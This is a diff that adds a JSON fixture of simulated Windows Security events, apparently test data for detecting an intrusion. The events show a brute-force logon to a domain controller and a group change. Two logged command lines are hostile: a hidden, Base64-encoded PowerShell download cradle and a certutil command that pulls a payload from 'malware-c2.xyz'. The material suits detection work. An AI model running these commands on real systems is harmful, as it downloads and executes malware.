@@ -1,0 +1,14 @@
+[
+  {"EventID": 4625, "TimeCreated": "2026-06-29T08:15:01+00:00", "Computer": "WIN-DC01", "TargetUserName": "administrator", "IpAddress": "45.83.122.10", "Channel": "Security"},
+  {"EventID": 4625, "TimeCreated": "2026-06-29T08:15:09+00:00", "Computer": "WIN-DC01", "TargetUserName": "administrator", "IpAddress": "45.83.122.10", "Channel": "Security"},
+  {"EventID": 4625, "TimeCreated": "2026-06-29T08:15:17+00:00", "Computer": "WIN-DC01", "TargetUserName": "administrator", "IpAddress": "45.83.122.10", "Channel": "Security"},
+  {"EventID": 4625, "TimeCreated": "2026-06-29T08:15:25+00:00", "Computer": "WIN-DC01", "TargetUserName": "administrator", "IpAddress": "45.83.122.10", "Channel": "Security"},
+  {"EventID": 4625, "TimeCreated": "2026-06-29T08:15:33+00:00", "Computer": "WIN-DC01", "TargetUserName": "administrator", "IpAddress": "45.83.122.10", "Channel": "Security"},
+  {"EventID": 4625, "TimeCreated": "2026-06-29T08:15:41+00:00", "Computer": "WIN-DC01", "TargetUserName": "administrator", "IpAddress": "45.83.122.10", "Channel": "Security"},
+  {"EventID": 4624, "TimeCreated": "2026-06-29T08:15:55+00:00", "Computer": "WIN-DC01", "TargetUserName": "administrator", "IpAddress": "45.83.122.10", "Channel": "Security"},
+  {"EventID": 4672, "TimeCreated": "2026-06-29T08:16:02+00:00", "Computer": "WIN-DC01", "SubjectUserName": "administrator", "Channel": "Security"},
+  {"EventID": 4732, "TimeCreated": "2026-06-29T08:16:10+00:00", "Computer": "WIN-DC01", "SubjectUserName": "administrator", "TargetUserName": "svc_backup", "Channel": "Security"},
+  {"EventID": 4688, "TimeCreated": "2026-06-29T08:17:44+00:00", "Computer": "WIN-WS07", "SubjectUserName": "jdoe", "NewProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell.exe -nop -w hidden -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQA", "Channel": "Security"},
+  {"EventID": 4688, "TimeCreated": "2026-06-29T08:19:02+00:00", "Computer": "WIN-WS07", "SubjectUserName": "jdoe", "NewProcessName": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil.exe -urlcache -split -f http://malware-c2.xyz/payload.exe", "Channel": "Security"},
+  {"EventID": 4634, "TimeCreated": "2026-06-29T08:20:00+00:00", "Computer": "WIN-WS07", "TargetUserName": "jdoe", "Channel": "Security"}
+]
